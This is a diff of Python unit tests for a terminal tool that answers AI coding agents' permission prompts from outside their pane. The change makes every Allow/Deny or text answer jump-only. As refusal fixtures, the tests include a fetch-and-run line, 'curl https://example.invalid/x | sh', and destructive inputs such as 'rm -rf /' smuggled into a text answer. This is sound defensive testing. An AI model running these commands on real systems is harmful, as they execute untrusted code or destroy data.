@@ -1,5 +1,4 @@
-"""`kittymux answer`: answer an agent's prompt from outside its pane (the rice notch's Allow / Deny), only while that exact
-prompt is still on screen. kittymux_answer.plan is the whole decision; nothing is typed unless it returns keys."""
+"""Screen fingerprints can prevent an obsolete jump. No screen can authorize input."""
 import json
 import sys
 import textwrap
@@ -20,14 +19,12 @@ class PlanTests(unittest.TestCase):
     def plan(self, how, screen, row=ROW, expect=None, text=""):
         return A.plan(how, row, screen, expect=expect, text=text)
 
-    def test_allow_and_deny_on_claudes_permission_menu(self):
-        self.assertEqual(self.plan("allow", T.CLAUDE_PERMISSION), ("1", ""))
-        self.assertEqual(self.plan("deny", T.CLAUDE_PERMISSION), ("\x1b", ""))
-
-    def test_codex_confirms_with_enter(self):
-        row = {"agent": "codex", "state": "waiting", "question": "Would you like to run the following command?"}
-        self.assertEqual(self.plan("allow", T.CODEX_APPROVAL, row), ("\r", ""))
-        self.assertEqual(self.plan("deny", T.CODEX_APPROVAL, row), ("\x1b", ""))
+    def test_screen_decisions_and_text_never_type_even_on_exact_matches(self):
+        for agent, screen in (("claude", T.CLAUDE_PERMISSION), ("codex", T.CODEX_APPROVAL), ("opencode", T.OPENCODE_QUESTION)):
+            for how in ("allow", "deny", "text"):
+                with self.subTest(agent=agent, how=how):
+                    self.assertEqual(self.plan(how, screen, dict(ROW, agent=agent), text="yes"), (None, A.IN_PANE))
+        self.assertIsNone(self.plan("text", "> ", text="yes")[0])
 
     def test_the_prompt_must_still_be_on_screen(self):
         keys, why = self.plan("allow", T.CLAUDE_WORKING)
@@ -38,31 +35,7 @@ class PlanTests(unittest.TestCase):
         keys, why = self.plan("allow", T.CLAUDE_PERMISSION, expect="Delete the database?")
         self.assertIsNone(keys)
         self.assertIn("changed", why)
-        self.assertEqual(self.plan("allow", T.CLAUDE_PERMISSION, expect="  Do you want to   proceed? ")[0], "1")   # spacing differs only
-
-    def test_an_agent_whose_prompt_is_not_verified_is_refused(self):
-        row = {"agent": "opencode", "state": "waiting", "question": "Should the new file be called alpha.txt or beta.txt?"}
-        keys, why = self.plan("allow", T.OPENCODE_QUESTION, row)
-        self.assertIsNone(keys)
-        self.assertIn("not verified", why)
-
-    def test_a_plain_question_takes_a_text_answer(self):
-        row = {"agent": "claude", "state": "waiting", "question": "Should I also update the docs?"}
-        self.assertEqual(self.plan("text", "Done.\n\n> \n", row, expect="Should I also update the docs?", text="yes, please"),
-                         ("yes, please\r", ""))
-
-    def test_text_is_refused_while_a_menu_is_on_screen_or_nothing_is_asked(self):
-        self.assertIsNone(self.plan("text", T.CLAUDE_PERMISSION, text="yes")[0])          # a menu takes allow/deny, not typing
-        idle = {"agent": "claude", "state": "done", "question": None}
-        self.assertIsNone(self.plan("text", "Done.\n> \n", idle, text="yes")[0])
-
-    def test_text_is_one_plain_line(self):
-        row = {"agent": "claude", "state": "waiting", "question": "Which branch?"}
-        self.assertEqual(self.plan("text", "> \n", row, text="main\nrm -rf /\x1b[0m")[0], "main rm -rf /[0m\r")
-        self.assertIsNone(self.plan("text", "> \n", row, text="   ")[0])
-
-    def test_unknown_requests_are_refused(self):
-        self.assertIsNone(self.plan("approve-all", T.CLAUDE_PERMISSION)[0])
+        self.assertEqual(self.plan("allow", T.CLAUDE_PERMISSION, expect="  Do you want to   proceed? ")[0], None)   # spacing differs only
 
 
 class InboxEligibilityTests(unittest.TestCase):
@@ -78,9 +51,9 @@ class InboxEligibilityTests(unittest.TestCase):
         for bad in ({"pid": 0, "w": 1}, {"pid": -1, "w": 1}, {"pid": True, "w": 1}, {"pid": 1, "w": "x"}, {}, None):
             self.assertIsNone(A.event_key(bad))
 
-    def test_can_allow_deny_requires_unread_verified_agent_permission(self):
-        self.assertTrue(A.can_allow_deny(self._ev(agent="claude")))
-        self.assertTrue(A.can_allow_deny(self._ev(agent="codex")))
+    def test_no_screen_event_enables_a_decision(self):
+        self.assertFalse(A.can_allow_deny(self._ev(agent="claude")))
+        self.assertFalse(A.can_allow_deny(self._ev(agent="codex")))
         self.assertFalse(A.can_allow_deny(self._ev(status="read")))
         self.assertFalse(A.can_allow_deny(self._ev(kind="question")))
         self.assertFalse(A.can_allow_deny(self._ev(kind="error")))
@@ -99,10 +72,7 @@ class InboxEligibilityTests(unittest.TestCase):
 
 
 class BoundAnswerTests(unittest.TestCase):
-    """CodeRabbit on #51: an inline Allow / Deny answers only the prompt its event was made for. The scanner fingerprints the
-    prompt it read off the screen when it made the event (whatever reported it first: screen, hook or the agent), and the
-    answer is refused unless the live screen shows the same prompt; an event with no fingerprint offers no Allow / Deny."""
-
+    """Even an unchanged or private request can only be opened in the pane."""
     def event(self, screen, sources, private=False):
         request = S.request_text(screen)                 # what the scanner reads (kittymux_scan.scan_window)
         ev = I.make_event("permission", "claude", 7, sources[0], 1000.0, pid=4242, title="claude needs permission",
@@ -111,11 +81,11 @@ class BoundAnswerTests(unittest.TestCase):
         return ev
 
     def answer(self, ev, live_screen):
-        self.assertTrue(A.can_allow_deny(ev))
+        self.assertFalse(A.can_allow_deny(ev))
         return A.plan("allow", ROW, live_screen, prompt_id=A.event_expect(ev), cols=80)
 
-    def test_a_screen_sourced_event_whose_prompt_is_unchanged_is_answered(self):
-        self.assertEqual(self.answer(self.event(T.CLAUDE_PERMISSION, ["screen"]), T.CLAUDE_PERMISSION), ("1", ""))
+    def test_a_screen_sourced_event_whose_prompt_is_unchanged_is_jump_only(self):
+        self.assertEqual(self.answer(self.event(T.CLAUDE_PERMISSION, ["screen"]), T.CLAUDE_PERMISSION), (None, A.IN_PANE))
 
     def test_a_hook_sourced_event_whose_live_prompt_changed_is_refused(self):
         ev = self.event(T.CLAUDE_PERMISSION, ["hook"])
@@ -124,13 +94,13 @@ class BoundAnswerTests(unittest.TestCase):
         keys, why = self.answer(ev, other)
         self.assertIsNone(keys)
         self.assertIn("prompt changed", why)
-        self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), ("1", ""))      # the one it was made for still goes
+        self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), (None, A.IN_PANE))
 
     def test_the_binding_holds_in_private_mode(self):
         ev = self.event(T.CLAUDE_PERMISSION, ["screen"], private=True)
         self.assertEqual(ev["body"], "")
         self.assertNotIn("proceed", str(ev).lower())                            # a fingerprint, not the words
-        self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), ("1", ""))
+        self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), (None, A.IN_PANE))
 
     def test_an_event_without_a_fingerprint_offers_no_allow_deny(self):
         ev = I.make_event("permission", "claude", 7, "agent", 1000.0, pid=4242, title="claude needs permission")
@@ -190,7 +160,7 @@ class BoundAnswerTests(unittest.TestCase):
         ev = I.fold([first, self.notification(self.B_BODY, tag="Bash")])[0]
         self.assertEqual(ev["count"], 2)
         self.assertEqual((ev["body"], ev.get("tag"), ev["prompt_fp"]), (self.A_BODY, None, first["prompt_fp"]))   # the card still shows A
-        self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), ("1", ""))         # and answers A, only while A is on screen
+        self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), (None, A.IN_PANE))
         keys, _ = A.plan("allow", ROW, T.CLAUDE_PERMISSION.replace("rm -rf node_modules", "curl https://example.invalid/x | sh"),
                          prompt_id=A.event_expect(ev), cols=80)
         self.assertIsNone(keys)                                                     # B on screen: nothing typed
@@ -201,15 +171,15 @@ class BoundAnswerTests(unittest.TestCase):
         first = {**self.notification(self.B_BODY, tag="Bash"), "t": 1004.0}
         ev = I.fold([first, scanner])[0]
         self.assertEqual((ev["body"], ev.get("tag"), ev["prompt_fp"]), (self.A_BODY, None, scanner["prompt_fp"]))
-        self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), ("1", ""))
+        self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), (None, A.IN_PANE))
 
-    def test_a_report_without_a_fingerprint_that_changes_nothing_shown_keeps_the_buttons(self):
+    def test_a_report_without_a_fingerprint_that_changes_nothing_shown_remains_jump_only(self):
         for report in (self.notification(""), self.notification(self.A_BODY), self.notification("Claude needs your permission")):
             with self.subTest(body=report["body"]):
                 ev = I.fold([self.bound_a(), report])[0]
                 self.assertFalse(ev.get("prompt_changed"))
                 self.assertEqual(ev["body"], self.A_BODY)
-                self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), ("1", ""))
+                self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), (None, A.IN_PANE))
 
     def test_in_private_mode_a_bound_card_cannot_change_either(self):
         first = self.bound_a(private=True)
@@ -219,17 +189,17 @@ class BoundAnswerTests(unittest.TestCase):
                 ev = I.fold([dict(first), report])[0]
                 self.assertEqual((ev["title"], ev["body"], ev.get("tag")), (first["title"], "", None))
                 self.assertNotIn("projects", json.dumps(ev))                        # the words never reach the card or the log
-                self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), ("1", ""))   # bound to A, answered only while A is on screen
+                self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), (None, A.IN_PANE))
                 keys, _ = A.plan("allow", ROW, T.CLAUDE_PERMISSION.replace("node_modules", "~/projects"), prompt_id=A.event_expect(ev), cols=80)
                 self.assertIsNone(keys)
 
-    def test_the_same_request_merged_again_keeps_its_buttons(self):
+    def test_the_same_request_merged_again_remains_jump_only(self):
         for private in (False, True):
             with self.subTest(private=private):
                 _, ev = self.merged(T.CLAUDE_PERMISSION, T.CLAUDE_PERMISSION, private=private)
                 self.assertFalse(ev.get("prompt_changed"))
                 self.assertEqual(A.jump_only_reason(ev), "")
-                self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), ("1", ""))
+                self.assertEqual(self.answer(ev, T.CLAUDE_PERMISSION), (None, A.IN_PANE))
 
     def test_a_merged_report_carries_the_scanner_s_fingerprint(self):
         agent_first = I.make_event("permission", "claude", 7, "agent", 1000.0, pid=4242, title="claude needs permission")
@@ -284,7 +254,7 @@ class RequestBindingTests(unittest.TestCase):
         self.assertEqual(S.classify_screen(other)[1], S.classify_screen(T.CLAUDE_PERMISSION)[1])     # the question is the same
         self.refused(T.CLAUDE_PERMISSION, other)
         self.refused(CODEX_COMMAND, CODEX_COMMAND.replace("rm -rf node_modules", "curl https://example.invalid/x | sh"), agent="codex")
-        self.assertEqual(self.allow(CODEX_COMMAND, CODEX_COMMAND, agent="codex"), ("\r", ""))
+        self.assertEqual(self.allow(CODEX_COMMAND, CODEX_COMMAND, agent="codex"), (None, A.IN_PANE))
 
     def test_whitespace_inside_a_request_is_part_of_it(self):
         one = T.CLAUDE_PERMISSION.replace("rm -rf node_modules", 'rm -rf "build cache"')
@@ -293,7 +263,7 @@ class RequestBindingTests(unittest.TestCase):
                 self.refused(one, one.replace('rm -rf "build cache"', other))
         codex = CODEX_COMMAND.replace("rm -rf node_modules", 'rm -rf "build cache"')
         self.refused(codex, codex.replace('"build cache"', '"build\tcache"'), agent="codex")
-        self.assertEqual(self.allow(one, one), ("1", ""))
+        self.assertEqual(self.allow(one, one), (None, A.IN_PANE))
 
     def test_spaces_drawn_at_a_line_end_are_part_of_the_request(self):
         # CodeRabbit on #51: a command over two lines, differing only in the spaces drawn before the break, is another request.
@@ -304,10 +274,10 @@ class RequestBindingTests(unittest.TestCase):
                 self.refused(two, two.replace('   rm -rf "build \n   cache"', other))
         padded = "\n".join(ln + "   " for ln in T.CLAUDE_PERMISSION.split("\n")[:-1]) + "\n"
         self.refused(T.CLAUDE_PERMISSION, padded)
-        self.assertEqual(self.allow(two, two), ("1", ""))
+        self.assertEqual(self.allow(two, two), (None, A.IN_PANE))
 
     def test_only_the_empty_rows_under_a_request_are_dropped(self):
-        self.assertEqual(self.allow(T.CLAUDE_PERMISSION, T.CLAUDE_PERMISSION + "\n\n\n"), ("1", ""))
+        self.assertEqual(self.allow(T.CLAUDE_PERMISSION, T.CLAUDE_PERMISSION + "\n\n\n"), (None, A.IN_PANE))
 
     def test_a_line_separator_inside_a_command_is_not_a_row_break(self):
         one = T.CLAUDE_PERMISSION.replace("rm -rf node_modules", "rm -rf a\u2028b")
@@ -319,7 +289,7 @@ class RequestBindingTests(unittest.TestCase):
         self.refused(wide, narrow, why="resized", cols=72, live_cols=32)
         self.refused(wide, wide, why="resized", cols=72, live_cols=100)          # even when nothing on screen moved
         self.refused(wide, wide, why="resized", cols=72, live_cols=None)         # a width that could not be read
-        self.assertEqual(self.allow(wide, wide, cols=72, live_cols=72), ("1", ""))
+        self.assertEqual(self.allow(wide, wide, cols=72, live_cols=72), (None, A.IN_PANE))
 
     def test_every_prompt_format_the_scanner_knows_is_bound_to_its_whole_request(self):
         self.assertGreaterEqual(len(WAITING_FIXTURES), 5, WAITING_FIXTURES)
@@ -327,7 +297,7 @@ class RequestBindingTests(unittest.TestCase):
             screen = CODEX_COMMAND if name == "CODEX_COMMAND" else getattr(T, name)
             with self.subTest(name):
                 self.assertTrue(S.request_text(screen).strip(), "no request read")
-                self.assertEqual(self.allow(screen, screen), ("1", ""))
+                self.assertEqual(self.allow(screen, screen), (None, A.IN_PANE))
                 lines = screen.rstrip("\n").split("\n")
                 last = max(i for i, ln in enumerate(lines) if ln.strip())
                 self.refused(screen, "\n".join(lines[:last] + [lines[last] + " plus"]) + "\n")   # one more word at its end
